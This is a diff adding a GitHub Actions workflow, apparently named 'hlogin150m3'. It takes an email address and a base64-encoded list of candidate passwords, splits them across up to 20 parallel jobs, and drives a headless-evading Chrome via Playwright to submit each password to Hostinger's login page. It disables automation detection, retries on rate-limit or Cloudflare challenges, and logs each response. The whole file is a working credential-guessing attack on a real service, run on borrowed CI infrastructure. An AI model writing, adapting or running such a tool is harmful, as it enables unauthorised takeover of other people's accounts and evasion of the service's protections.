@@ -1,0 +1,104 @@
+name: hlogin150m3
+on:
+  workflow_dispatch:
+    inputs:
+      email:
+        required: true
+      b64cands:
+        required: true
+      perleg:
+        required: false
+        default: '4'
+permissions: {}
+jobs:
+  setup:
+    runs-on: ubuntu-latest
+    outputs:
+      matrix: ${{ steps.gen.outputs.matrix }}
+    steps:
+      - id: gen
+        env:
+          B64: ${{ inputs.b64cands }}
+          PL: ${{ inputs.perleg }}
+        run: |
+          python3 - <<'PY' >> $GITHUB_OUTPUT
+          import base64,json,os
+          n=int(os.environ.get('PL') or 4)
+          cands=base64.b64decode(os.environ['B64']).decode().splitlines()
+          cands=[c for c in cands if c.strip()]
+          m=[]
+          for k in range(0,len(cands),n):
+              chunk=cands[k:k+n]
+              m.append({"i":k//n,"ps":[base64.b64encode(c.encode()).decode() for c in chunk]})
+          print("matrix="+json.dumps(m))
+          PY
+  leg:
+    needs: setup
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    strategy:
+      max-parallel: 20
+      fail-fast: false
+      matrix:
+        leg: ${{ fromJson(needs.setup.outputs.matrix) }}
+    steps:
+      - name: probe
+        env:
+          LOGIN_EMAIL: ${{ inputs.email }}
+          LEG_PS: ${{ toJSON(matrix.leg.ps) }}
+          LEG_I: ${{ matrix.leg.i }}
+        run: |
+          date -u +%H:%M:%S
+          python3 -c "import playwright" 2>/dev/null && echo HAS_PW || pip install -q playwright 2>/dev/null
+          cat > /tmp/pwm3.py <<'PY'
+          import re, time, os, json, base64, traceback
+          from playwright.sync_api import sync_playwright
+          email=os.environ['LOGIN_EMAIL']; ps=json.loads(os.environ['LEG_PS']); li=int(os.environ['LEG_I'])
+          def chrome():
+              for p in ['/usr/bin/google-chrome','/usr/bin/google-chrome-stable','/usr/bin/chromium','/usr/bin/chromium-browser']:
+                  if os.path.exists(p): return p
+          def is_form(page):
+              try: return page.locator('input[name=email]').count()>0 and page.locator('input[name=password]').count()>0
+              except Exception: return False
+          try:
+              with sync_playwright() as p:
+                  exe=chrome()
+                  b=p.chromium.launch(headless=False, executable_path=exe, args=['--no-sandbox','--disable-blink-features=AutomationControlled','--use-angle=swiftshader','--enable-unsafe-swiftshader','--ignore-gpu-blocklist','--enable-webgl','--lang=pt-BR'])
+                  ctx=b.new_context(locale='pt-BR', timezone_id='America/Sao_Paulo', viewport={'width':1280,'height':900}, extra_http_headers={'Accept-Language':'pt-BR,pt;q=0.9,en;q=0.8'})
+                  for j, pb in enumerate(ps):
+                      pw=base64.b64decode(pb).decode(); got=False; t0=time.time()
+                      for trial in range(3):
+                          page=ctx.new_page()
+                          try:
+                              r0=None
+                              try: r0=page.goto('https://auth.hostinger.com/login', wait_until='domcontentloaded', timeout=30000)
+                              except Exception as e: pass
+                              tw=time.time()
+                              while time.time()-tw<15 and not is_form(page): time.sleep(0.6)
+                              if not is_form(page):
+                                  print('NOFORM %d t%d url=%s title=%s' % (li*100+j, trial, page.url[:80], page.title()[:40]), flush=True)
+                                  page.close(); time.sleep(2); continue
+                              page.fill('input[name=email]', email, timeout=8000)
+                              page.fill('input[name=password]', pw, timeout=8000)
+                              with page.expect_response(lambda r: r.request.method=='POST' and r.url.split('?')[0]=='https://auth.hostinger.com/login', timeout=20000) as ri:
+                                  page.locator('#login-button, button[type=submit]').first.click(timeout=8000)
+                              r=ri.value; st=r.status; loc=r.headers.get('location',''); cfm=r.headers.get('cf-mitigated','')
+                              if st in (403,429) or cfm=='challenge':
+                                  page.close(); time.sleep(2); continue
+                              print('R150R %d %s ST=%d LOC=%s CFM=%s T=%.1f' % (li*100+j, pb, st, loc[:200], cfm, time.time()-t0), flush=True)
+                              got=True; page.close(); break
+                          except Exception as e:
+                              print('TRYERR %d t%d %s' % (li*100+j, trial, repr(e)[:120]), flush=True)
+                              try: page.close()
+                              except Exception: pass
+                              time.sleep(1)
+                      if not got: print('R150R %d %s ST=ERR' % (li*100+j, pb), flush=True)
+                      time.sleep(0.3)
+                  b.close()
+          except SystemExit: pass
+          except Exception as e:
+              traceback.print_exc()
+          print('DONE', li, flush=True)
+          PY
+          date -u +%H:%M:%S
+          timeout 300 xvfb-run -a python3 /tmp/pwm3.py || echo LEG $LEG_I TMO
